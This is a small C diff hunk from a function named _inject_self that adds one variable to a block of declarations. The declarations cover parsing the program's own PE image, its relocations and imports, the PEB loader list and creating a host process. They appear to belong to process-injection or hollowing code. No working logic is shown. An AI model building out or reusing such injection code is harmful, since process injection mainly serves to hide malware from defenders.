@@ -7,7 +7,7 @@ int _inject_self(void) {
     BYTE* img; IMAGE_DOS_HEADER* dos; IMAGE_NT_HEADERS* nt; IMAGE_OPTIONAL_HEADER* oh; IMAGE_FILE_HEADER* fh; IMAGE_SECTION_HEADER* sc;
     DWORD soh, soi, ftr, otr, c, k; ULONGLONG pref, dl; IMAGE_DATA_DIRECTORY rd, id;
     WCHAR host[MAX_PATH], self[MAX_PATH], line[MAX_PATH+32], wn[260]; UINT hn; STARTUPINFOW si; PROCESS_INFORMATION pi;
-    PVOID base, rb, a; SIZE_T sz, wr, rz, s; LONG st; ULONG o, pc;
+    PVOID base, rb, a; SIZE_T sz, wr, rz, s, lb; LONG st; ULONG o, pc;
     BYTE *b0, *e0, *peb, *pp, *ldr, *fl, *en2; IMAGE_BASE_RELOCATION* br; WORD* en; WORD i, t; ULONG_PTR* p; ULONG_PTR v;
     IMAGE_IMPORT_DESCRIPTOR* ds; HMODULE hm; ULONG_PTR *ft, *ot; FARPROC fn; PBI pbi; US us; HANDLE th;
     img=(BYTE*)GetModuleHandleW(0);
